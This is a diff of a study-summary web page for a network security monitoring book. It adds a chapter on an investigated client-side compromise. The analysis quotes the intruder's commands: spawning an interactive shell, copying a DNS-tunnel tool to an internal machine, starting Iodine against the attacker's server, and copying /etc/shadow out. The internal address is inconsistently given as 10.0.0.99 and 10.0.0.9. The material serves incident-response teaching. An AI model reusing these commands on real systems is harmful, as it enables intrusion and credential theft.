@@ -738,7 +738,7 @@ html[data-theme="light"] .bs-fig figcaption { color: #93a0b3; }
             <div class="bs-chips">
                 <span class="bs-chip">13 chapters</span>
                 <span class="bs-chip">free tools: Security Onion, Bro, Snort, Suricata</span>
-                <span class="bs-chip">chapters 1 to 10 done, 11 to 13 next</span>
+                <span class="bs-chip">chapters 1 to 11 done, 12 to 13 next</span>
                 <span class="bs-chip"><a href="https://nostarch.com/nsm" target="_blank" rel="noopener">the book &nearr;</a></span>
             </div>
         </header>
@@ -1339,11 +1339,79 @@ html[data-theme="light"] .bs-fig figcaption { color: #93a0b3; }
                     <p>Now the escalation and resolution steps from Chapter 9, in order. Find the owners of both machines and explain what was taken. Disconnect 192.168.3.5, because an encrypted session of unknown content means it cannot be trusted. Decide whether the theft is Breach 2 or Breach 1 by asking how sensitive those keys are. Ask what else the stolen material opens: reused accounts, configuration that grants access elsewhere, partners or customers now at risk. Bring in legal and the business. And retire the machine rather than clean it, since the book's rule is to rebuild anything the adversary is known to have used.</p>
                     <p class="bs-src">Sources: <a href="#src-1">[1] the book</a>, Chapter 10 (pages 207 to 233)</p>
                 </section>
-
                 <section class="bs-sec" id="c11">
-                    <span class="bs-sec-num">Chapter 11 · page 235</span>
-                    <h2>Client-side compromise</h2>
-                    <p><em>Summary in progress.</em> This chapter is next in the queue and will be added in a later update to this page.</p>
+                    <span class="bs-sec-num">Chapter 11 &middot; page 235</span>
+                    <h2>Client-side compromise: a worked case</h2>
+                    <p>A <strong>client-side compromise</strong> is the other big category: the intruder does not attack a server, he gets a person's own application to run his code. The application can be a browser, an email client, a media player, anything that reads content from the network. It is harder to stop and harder to notice than a server attack, because nothing about the traffic looks like an attack on your perimeter; it looks like an employee working.</p>
+                    <p>Three routes dominate, and they share one feature: the intruder creates something unsafe for a user to consume. A <strong>phishing</strong> email carries a malicious document or a link. A website the user visits serves the malicious code. A social media message does the same. The nastier variant is the <strong>watering hole</strong>, where the intruder compromises a legitimate site his targets are known to read (a human rights or think-tank site, say) and waits; it is less precise than a targeted email and much harder to see, because the victim is simply browsing.</p>
+                    <p>The severity scale reads the same way as Chapter 10: an attempted exploit is a Cat 3, success at user level is a Cat 2, admin or root access is a Cat 1, a C2 channel is a Breach 3, and data leaving is Breach 2 or Breach 1.</p>
+
+                    <h3>It starts with a phone call</h3>
+                    <p>The Vivian's Pets team takes a call from a user. She was searching Twitter for mentions of her username and found a tweet from an account she did not know, <em>Callbackpnsm</em>, mentioning "updates to our health care plan" with a link to a site with <em>healthcarenews</em> in the address. She pasted the link into Firefox. She remembers a prompt about installing Java, then a blank page.</p>
+                    <p>That is the whole of the initial evidence, and it is worth noticing how much it already tells you: an unsolicited link, a Java prompt, nothing on screen. Java in a browser was, for years, the most reliable way to turn a visit into code execution.</p>
+
+                    <h3>ELSA first: what did that address do</h3>
+                    <p>The analyst searches ELSA for the address in the tweet, 203.0.113.15, with a time window that starts before the call. ELSA reports 244 records and shows the oldest first. The alerts are not subtle: <em>malicious Java applet</em>, <em>Vulnerable Java Version 1.7.x Detected</em>, and <em>0day JRE 17 metasploit Exploit Class</em>. The records also name the victim: 172.16.0.37.</p>
+                    <p>Rather than paging through 244 records, he uses ELSA's field summary: click the <code>program</code> element and ELSA groups the records by which tool produced them. Snort dominates, with two Bro HTTP records and one Bro connection record.</p>
+                    <div class="bs-points">
+                        <div class="bs-point"><span class="bs-point-label">The HTTP log</span><p>Two requests: one for the healthcarenews page, and one for <code>healthcarenews/Exploit.jar.pack.gz</code>, which by its name is a packed Java archive. A <strong>JAR</strong> is a Java program packaged in a single file.</p></div>
+                        <div class="bs-point"><span class="bs-point-label">The alert summary</span><p>Clicking the signature link groups the Snort alerts by name, and they include Meterpreter <code>core_channel</code> and <code>stdapi</code> messages with Command Request and Command Response.</p></div>
+                        <div class="bs-point"><span class="bs-point-label">Scope check</span><p>Grouping by source and destination address shows only two addresses in the whole record set: the attacker's and the victim's. This address did not touch anything else.</p></div>
+                    </div>
+                    <p>Those alert names need unpacking. <strong>Metasploit</strong> is a free exploitation framework; <strong>Meterpreter</strong> is its remote-control payload, the code that runs on a victim after the break-in and gives the attacker a console. <code>core_channel</code> and <code>stdapi</code> are Meterpreter's internal commands and its standard API: a Command Request from the attacker and a Command Response from the victim is the sound of a machine being driven.</p>
+
+                    <h3>Following the victim to a second machine</h3>
+                    <p>Then he turns the query around and searches for the victim, 172.16.0.37, grouped by program. The alerts there are dull (package management, probably updates), but the destination summary is not: five connections to 10.0.0.99, an internal address. Clicking that address shows three SSH connections from the victim to 10.0.0.9, two of which also appear as "heuristic detections" in Bro's <code>notice.log</code>. (SSH is the encrypted remote login protocol; <code>scp</code>, mentioned later, copies files over it.)</p>
+                    <p>Querying 10.0.0.9 in turn shows 121 Snort alerts, 23 connection records, 18 DNS records, 2 notices and one HTTP record, and all of it looks like package management. So either the case is small, or the sensor is not seeing everything.</p>
+
+                    <h3>When the sensor itself is the problem</h3>
+                    <p>That question has a check, and it is one of the most useful things in the book. Bro keeps a <code>capture_loss.log</code> that reports how much traffic it failed to process. In this case one interface reports <code>89.977%</code> lost over a fifteen-minute window. Bro was dropping nine packets in ten, almost certainly because it ran out of memory trying to inspect two busy segments on one box.</p>
+                    <p>Here is why NSM collects several kinds of data. Netsniff-ng had been writing packets straight to disk without inspecting them, so the full content was intact even while Bro was blind. The analyst takes that pcap (163 MB) and runs Bro against it again: <code>bro -r snort.log.1363441680</code>. Offline, Bro has time to process everything, and it writes a fresh set of logs. One of them is <code>dns.log</code> at 44 MB, which is absurd for a 163 MB capture, and absurd is exactly what you want to look at.</p>
+
+                    <h3>A tunnel hidden in DNS</h3>
+                    <p>Reading the log by hand, the pattern appears. A normal query asks for an A record: give me the address for daisy.ubuntu.com. Then, from 10.0.0.99 to 203.0.113.8, come queries for names like <code>labhl2pekjmnzoaoteostk4ms4xfhzma.practicalnsm.com</code>, with a query type of NULL, which has no legitimate everyday purpose, and with long random labels. Later entries carry binary garbage in the hostname itself.</p>
+                    <p>That is a <strong>covert channel</strong>: the intruder is sending data inside DNS queries. It is slow, because a hostname holds only so many bytes, but it works almost anywhere, because blocking DNS breaks the network. This log holds more than 65,000 such records. (The tool doing it, as the next section shows, is <strong>Iodine</strong>, which wraps a tunnel inside DNS so the two ends can talk over what looks like name resolution.)</p>
+                    <p>Four addresses now matter: 172.16.0.37 (the laptop, wireless), 10.0.0.99 (the internal machine), and 203.0.113.15 and 203.0.113.8 (the intruder's two systems).</p>
+
+                    <h3>Reading the command channel</h3>
+                    <p>Grouping the attacker's records by destination port shows two ports that stand out: 54056, which the Snort alerts tie to Meterpreter, and 4444, the default port for Metasploit's handler. Argus session data settles the sequence: three connections from the laptop to 203.0.113.15 on port 8080 (the web server serving the fake healthcare page), then one session from the laptop's port 54056 to 203.0.113.15 on port 4444 carrying 834 KB. The laptop called out, and then held a long conversation.</p>
+                    <p>He then asks CapMe for a transcript of that port 4444 session. It is 642 KB and it is binary, because Meterpreter is not a text protocol, but the strings are readable and they tell the story in order: the payload identifies itself, <code>sysinfo</code> returns the host <code>wirubu32</code> and kernel <code>Linux 3.5.0-25-generic (i386)</code>, <code>desktop_screenshot</code> returns a JFIF header (a JPEG image, so a screenshot of the user's screen), <code>net_config_get_interfaces</code> and <code>get_routes</code> map the network, and <code>getwd</code> returns <code>/home/ubu32</code>.</p>
+                    <p>Then the interesting part: <code>keylog.sh</code>. The script is visible in the transcript, and it is a <strong>keylogger</strong>, a program that records every keystroke. It lists the input devices with <code>xinput</code>, maps the keyboard with <code>xmodmap</code>, and appends the recorded keystrokes to <code>/tmp/.xkey.log</code>, telling the intruder to fetch that file with Meterpreter's download command. He then hides the script by moving it into the <code>.pulse</code> directory, makes it executable with <code>chmod</code>, and runs it.</p>
+                    <p>Next the payload receives <code>iodine_0.6.0~rc1-7_i386.deb</code>, a Debian package of the DNS tunnel tool. (<code>.deb</code> is Debian's installer format; <code>dpkg -i</code> installs it.) Then a neat trick: <code>python -c 'import pty;pty.spawn("/bin/bash")'</code> gives him a real interactive shell, because Meterpreter's own shell cannot answer a password prompt, and he is about to need one.</p>
+                    <p>The reason appears immediately: <code>scp iodine_0.6.0~rc1-7_i386.deb ubu32@10.0.0.99:/tmp</code>. He copies the tunnel tool to the internal machine as user <code>ubu32</code>. He could only do that with that user's password, and he had a keylogger running.</p>
+
+                    <h3>Stage 2: root on the second machine, and a tunnel out</h3>
+                    <p>He logs in over SSH, runs <code>sudo bash</code>, and the transcript shows the password typed: <code>wonderubu</code>. Now root. <code>dpkg -i</code> installs Iodine, and he starts it: <code>iodine -r 203.0.113.8 practicalnsm.com</code>, pointing the client at his own server and using that domain for the DNS traffic. The server answers with <code>Server tunnel IP is 10.10.0.1</code>, and a <code>ping</code> to 10.10.0.1 succeeds, so the tunnel is up: the two ends now have a private IP path, carried inside DNS.</p>
+                    <p>Inside that tunnel he reads <code>/etc/shadow</code> (the password hashes), copies it out with <code>scp</code> to <code>raybourque@10.10.0.1</code>, then writes a full recursive directory listing of the disk to <code>intubu32.ls-alR.txt</code> and copies that out too. (The transcript even shows the FTP-style progress line and the password <code>Bru1ns</code>, which is the intruder's own account on his server.)</p>
+                    <figure class="bs-fig">
+                        <svg viewBox="0 0 720 300" role="img" aria-label="Two stages: laptop compromised by a Java exploit, then pivot to an internal machine and a DNS tunnel out">
+                            <rect x="30" y="40" width="150" height="60" rx="8" fill="#121a24" stroke="#2b3542"/>
+                            <text x="105" y="64" text-anchor="middle" class="lbl-sm">LAPTOP</text>
+                            <text x="105" y="84" text-anchor="middle" class="lbl-sm">172.16.0.37</text>
+                            <rect x="30" y="200" width="150" height="60" rx="8" fill="#121a24" stroke="#2b3542"/>
+                            <text x="105" y="224" text-anchor="middle" class="lbl-sm">INTERNAL</text>
+                            <text x="105" y="244" text-anchor="middle" class="lbl-sm">10.0.0.99</text>
+                            <rect x="290" y="40" width="170" height="60" rx="8" fill="#121a24" stroke="#f0c419" stroke-opacity="0.7"/>
+                            <text x="375" y="64" text-anchor="middle" class="lbl-sm">INTRUDER 1</text>
+                            <text x="375" y="84" text-anchor="middle" class="lbl-sm">203.0.113.15</text>
+                            <rect x="290" y="200" width="170" height="60" rx="8" fill="#121a24" stroke="#f0c419" stroke-opacity="0.7"/>
+                            <text x="375" y="224" text-anchor="middle" class="lbl-sm">INTRUDER 2</text>
+                            <text x="375" y="244" text-anchor="middle" class="lbl-sm">203.0.113.8</text>
+                            <path d="M182 70 L288 70" stroke="#39d0d8" stroke-width="1.5" fill="none"/>
+                            <text x="190" y="60" class="lbl-sm lbl-cyan">web + 4444</text>
+                            <path d="M182 230 L288 230" stroke="#f0c419" stroke-width="1.5" fill="none" stroke-dasharray="4 3"/>
+                            <text x="186" y="220" class="lbl-sm lbl-cyan">DNS tunnel</text>
+                            <path d="M105 102 L105 198" stroke="#58a6ff" stroke-width="1.5" fill="none"/>
+                            <text x="115" y="150" class="lbl-sm lbl-cyan">SSH with stolen password</text>
+                            <text x="30" y="288" class="lbl-sm">The laptop was the doorway. The damage happened one machine further in, and it left through DNS.</text>
+                        </svg>
+                        <figcaption>Stage 1 is the laptop and the Java exploit. Stage 2 is the pivot with a stolen password, and the exfiltration inside a DNS tunnel that a normal firewall happily passes.</figcaption>
+                    </figure>
+
+                    <h3>What the case teaches</h3>
+                    <p>The network evidence answered most of the questions, and it also shows where network evidence stops. The C2 channel happened to be unencrypted, so the transcript could be read. Had the intruder wrapped it in TLS, the team would have known a conversation happened and almost nothing about what was said. That is the argument for having host-based investigation available as well.</p>
+                    <p>It also shows two failures that were not the intruder's: a sensor sized for one segment was asked to watch two and dropped nine tenths of the traffic, and only the dumb capture tool saved the day. And it ends with the intruder's own mistake: hours later, the account tweeted a taunting message with a screenshot of the victim's desktop, which is the kind of operational security failure that helps identify an actor.</p>
+                    <p class="bs-src">Sources: <a href="#src-1">[1] the book</a>, Chapter 11 (pages 235 to 262)</p>
                 </section>
 
                 <section class="bs-sec" id="c12">
@@ -1368,7 +1436,7 @@ html[data-theme="light"] .bs-fig figcaption { color: #93a0b3; }
                     <span class="bs-sec-num">Sources</span>
                     <h2>Where this comes from</h2>
                     <ul class="bs-sources">
-                        <li id="src-1"><span class="bs-srcnum">[1]</span> Richard Bejtlich, <em>The Practice of Network Security Monitoring: Understanding Incident Detection and Response</em>, No Starch Press, 2013 (<a href="https://nostarch.com/nsm" target="_blank" rel="noopener">publisher page</a>) <span class="bs-kind">book</span><span class="bs-cited">cited in: <a href="#how">Intro</a>, <a href="#c1">Ch 1</a>, <a href="#c2">Ch 2</a>, <a href="#c3">Ch 3</a>, <a href="#c4">Ch 4</a>, <a href="#c5">Ch 5</a>, <a href="#c6">Ch 6</a>, <a href="#c7">Ch 7</a>, <a href="#c8">Ch 8</a>, <a href="#c9">Ch 9</a>, <a href="#c10">Ch 10</a></span></li>
+                        <li id="src-1"><span class="bs-srcnum">[1]</span> Richard Bejtlich, <em>The Practice of Network Security Monitoring: Understanding Incident Detection and Response</em>, No Starch Press, 2013 (<a href="https://nostarch.com/nsm" target="_blank" rel="noopener">publisher page</a>) <span class="bs-kind">book</span><span class="bs-cited">cited in: <a href="#how">Intro</a>, <a href="#c1">Ch 1</a>, <a href="#c2">Ch 2</a>, <a href="#c3">Ch 3</a>, <a href="#c4">Ch 4</a>, <a href="#c5">Ch 5</a>, <a href="#c6">Ch 6</a>, <a href="#c7">Ch 7</a>, <a href="#c8">Ch 8</a>, <a href="#c9">Ch 9</a>, <a href="#c10">Ch 10</a>, <a href="#c11">Ch 11</a></span></li>
                     </ul>
                     <p class="bs-src">Written as a study summary in my own words, not as a replacement for the book. If a sentence here matters to a decision, read the chapter it came from. Page numbers are the book's own.</p>
                 </section>
